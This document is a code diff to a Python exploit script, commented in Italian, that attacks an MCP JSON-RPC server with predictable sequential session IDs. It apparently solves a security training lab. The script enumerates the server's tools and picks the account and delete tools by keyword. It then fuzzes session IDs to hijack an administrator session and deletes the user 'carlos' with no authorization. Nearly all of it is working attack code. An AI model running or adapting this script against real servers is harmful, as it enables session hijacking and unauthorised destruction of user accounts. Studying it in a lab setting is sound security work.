@@ -94,6 +94,10 @@ def rpc_initialize(rid=1):
     }
 
 
+def rpc_tools_list(rid=2):
+    return {"jsonrpc": "2.0", "id": rid, "method": "tools/list", "params": {}}
+
+
 def rpc_tools_call(name, arguments, rid=3):
     return {
         "jsonrpc": "2.0",
@@ -103,10 +107,48 @@ def rpc_tools_call(name, arguments, rid=3):
     }
 
 
-def account_username(session, base, sid):
-    """Recupera lo username associato a un Mcp-Session-Id tramite get_account_details, oppure None."""
+def find_tool(tools, keywords, required_params=None):
+    """Individua il tool più adatto cercando le keyword nel nome/descrizione e
+    verificando (se richiesto) che lo schema esponga certi parametri, invece di
+    fare affidamento su un nome di tool hardcoded.
+
+    tools: lista di oggetti tool da tools/list (ognuno con name/description/inputSchema).
+    keywords: termini (case-insensitive) da cercare in nome e descrizione.
+    required_params: parametri che lo schema del tool deve esporre, se indicati.
+    """
+    keywords = [k.lower() for k in keywords]
+    required_params = required_params or []
+    candidates = []
+    for t in tools:
+        name = (t.get("name") or "").lower()
+        desc = (t.get("description") or "").lower()
+        schema_params = set(
+            (t.get("inputSchema") or {}).get("properties", {}).keys()
+        )
+        if required_params and not set(required_params).issubset(schema_params):
+            continue
+        score = sum(2 for kw in keywords if kw in name) + sum(
+            1 for kw in keywords if kw in desc
+        )
+        if score > 0 or (required_params and not keywords):
+            candidates.append((score, t["name"]))
+    if not candidates:
+        raise RuntimeError(
+            f"Nessun tool trovato per keyword={keywords} required_params={required_params}"
+        )
+    candidates.sort(key=lambda c: c[0], reverse=True)
+    best_score = candidates[0][0]
+    best = sorted(name for score, name in candidates if score == best_score)
+    if len(best) > 1:
+        print(f"    [!] Più tool candidati a pari punteggio: {best} -> uso '{best[0]}'")
+    return best[0]
+
+
+def account_username(session, base, sid, account_tool):
+    """Recupera lo username associato a un Mcp-Session-Id tramite il tool 'account
+    details' individuato dinamicamente, oppure None."""
     resp, parsed = mcp(
-        session, base, rpc_tools_call("get_account_details", {}, rid=9), sid=sid
+        session, base, rpc_tools_call(account_tool, {}, rid=9), sid=sid
     )
     if resp.status_code != 200:
         return None
@@ -147,12 +189,23 @@ def main():
         f"    La nostra Mcp-Session-Id: {my_sid}  (numero sequenziale -> prevedibile)"
     )
 
+    # Passo 1bis: enumerazione dei tool ed individuazione dinamica di quelli serviti
+    # (account details e delete user), senza nomi hardcoded.
+    _, tools_resp = mcp(s, base, rpc_tools_list(), auth=api_key, sid=my_sid)
+    tools = tools_resp.get("result", {}).get("tools", [])
+    print(f"    tool esposti: {[t['name'] for t in tools]}")
+    account_tool = find_tool(tools, ["account", "profile", "me", "whoami"])
+    delete_tool = find_tool(
+        tools, ["delete", "remove", "user"], required_params=["username"]
+    )
+    print(f"    tool individuati: account='{account_tool}' delete='{delete_tool}'")
+
     # Passo 2: verifica dell'autenticazione basata sul solo Mcp-Session-Id.
     print(
-        "\n[*] Verifica auth-solo-sessione (get_account_details senza Authorization):"
+        f"\n[*] Verifica auth-solo-sessione ({account_tool} senza Authorization):"
     )
-    me = account_username(s, base, my_sid)
-    bogus = account_username(s, base, 100000)
+    me = account_username(s, base, my_sid, account_tool)
+    bogus = account_username(s, base, 100000, account_tool)
     print(
         f"    nostra session ID  -> utente: {me}   (il server si fida della sola sessione)"
     )
@@ -162,7 +215,7 @@ def main():
     print(f"\n[*] Fuzzing delle session ID da {my_sid - 1} a {my_sid - args.range} ...")
     admin_sid = None
     for sid in range(my_sid - 1, my_sid - args.range - 1, -1):
-        user = account_username(s, base, sid)
+        user = account_username(s, base, sid, account_tool)
         if user and user != args.user:
             print(f"    sessione attiva {sid} -> {user}")
         if user == "administrator":
@@ -176,12 +229,12 @@ def main():
 
     # Passo 4: rimozione dell'utente target utilizzando il session ID individuato.
     print(
-        f"\n[*] delete_user(carlos) con Mcp-Session-Id={admin_sid} e NESSUN Authorization ..."
+        f"\n[*] {delete_tool}(carlos) con Mcp-Session-Id={admin_sid} e NESSUN Authorization ..."
     )
     _, res = mcp(
         s,
         base,
-        rpc_tools_call("delete_user", {"username": "carlos"}, rid=4),
+        rpc_tools_call(delete_tool, {"username": "carlos"}, rid=4),
         sid=admin_sid,
     )
     print(f"    risposta del tool: {tool_text(res)}")
